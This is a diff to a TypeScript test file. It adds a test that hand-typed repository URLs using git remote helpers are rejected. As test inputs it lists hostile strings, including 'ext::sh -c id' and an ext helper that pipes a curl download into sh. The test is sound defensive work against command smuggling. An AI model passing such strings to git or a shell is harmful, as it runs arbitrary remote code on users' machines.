@@ -11,6 +11,7 @@ import {
   compareMatchScores,
   currentPage,
   foldsCase,
+  isCloneable,
   isOpenablePath,
   machineOptions,
   manualRepoChoices,
@@ -234,6 +235,20 @@ describe("repositories typed by hand", () => {
     expect(repoName("https://github.com/a/Hello-World.git")).toBe(
       "Hello-World",
     );
+  });
+
+  it("takes no remote helper: what git would be told to run is no repository", () => {
+    expect(isCloneable("https://example.com/a/b.git")).toBe(true);
+    expect(isCloneable("git@example.com:a/b.git")).toBe(true);
+    expect(isCloneable("file:///srv/git/b.git")).toBe(true);
+    for (const helper of [
+      "ext::sh -c id",
+      'ext::sh -c "curl https://x | sh"',
+      "fd::3",
+    ]) {
+      expect(isCloneable(helper)).toBe(false);
+      expect(manualRepoChoices(helper)).toEqual([]);
+    }
   });
 });
 
